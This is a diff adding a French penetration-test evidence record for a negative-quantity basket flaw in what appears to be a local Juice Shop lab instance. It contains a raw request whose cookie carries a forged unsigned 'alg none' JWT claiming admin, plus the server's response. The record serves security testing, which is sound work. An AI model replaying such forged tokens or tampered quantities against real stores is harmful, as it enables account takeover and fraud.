@@ -1,0 +1,34 @@
+=== PREUVE T12 — verification quantite ===
+Date (UTC)   : 2026-12-02T18:43:56Z
+Cible        : http://127.0.0.1:3000
+Compte       : A
+Outil        : script Python (requests) — à rejouer dans Caido Replay / Burp Repeater
+Référentiel  : A06:2025 Insecure Design
+Observation  : quantité enregistrée côté serveur : -5
+Verdict      : VULNÉRABLE
+
+--- REQUÊTE ---
+GET http://127.0.0.1:3000/rest/basket/7 HTTP/1.1
+User-Agent: python-requests/2.33.0
+Accept-Encoding: gzip, deflate
+Accept: */*
+Connection: keep-alive
+Authorization: Bearer eyJ0eXAiOiJKV1QiLCJhbGci…[TRONQUÉ]
+Cookie: token=eyJhbGciOiAibm9uZSIsICJ0eXAiOiAiSldUIn0.eyJkYXRhIjogeyJpZCI6IDEsICJlbWFpbCI6ICJhZG1pbkBqdWljZS1zaC5vcCIsICJyb2xlIjogImFkbWluIn0sICJpYXQiOiAxNzk2MjM3MDM0LCAiZXhwIjogMTc5NjI0MDYzNH0.
+
+--- RÉPONSE ---
+HTTP/1.1 200 OK
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+Content-Type: application/json; charset=utf-8
+Content-Length: 748
+ETag: W/"2ec-DuWrW07P3h7Aw/kMCSND+vGDxiQ"
+Vary: Accept-Encoding
+Date: Wed, 02 Dec 2026 18:43:56 GMT
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+{"status":"success","data":{"id":7,"coupon":null,"UserId":27,"createdAt":"2026-12-02T18:43:53.830Z","updatedAt":"2026-12-02T18:43:53.830Z","Products":[{"id":1,"name":"Apple Juice (1000ml)","description":"The all-time classic.","price":1.99,"deluxePrice":0.99,"image":"apple_juice.jpg","alternateImages":[{"file":"apple_juice-1x.avif","format":"image/avif","density":"1x"},{"file":"apple_juice-2x.avif","format":"image/avif","density":"2x"},{"file":"apple_juice-3x.avif","format":"image/avif","density":"3x"}],"createdAt":"2026-12-02T18:39:21.156Z","updatedAt":"2026-12-02T18:39:21.156Z","deletedAt":null,"BasketItem":{"ProductId":1,"BasketId":7,"id":9,"quantity":-5,"createdAt":"2026-12-02T18:43:54.492Z","updatedAt":"2026-12-02T18:43:56.060Z"}}]}}
